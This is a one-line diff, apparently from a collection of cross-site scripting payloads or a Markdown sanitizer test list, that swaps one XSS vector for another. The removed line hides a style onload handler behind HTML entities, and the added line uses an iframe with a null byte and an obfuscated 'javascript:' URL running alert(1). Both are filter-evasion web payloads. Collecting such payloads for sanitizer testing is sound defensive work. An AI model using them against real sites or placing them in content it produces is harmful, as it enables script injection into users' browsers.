@@ -1,1 +1,1 @@
-[XSS]("><style/onload=&lt;!--&#09;&gt;&#10;alert&#10;&lpar;1&rpar;>)
+[XSS]("><iframe/%00/ src=javaSCRIPT&colon;alert(1))
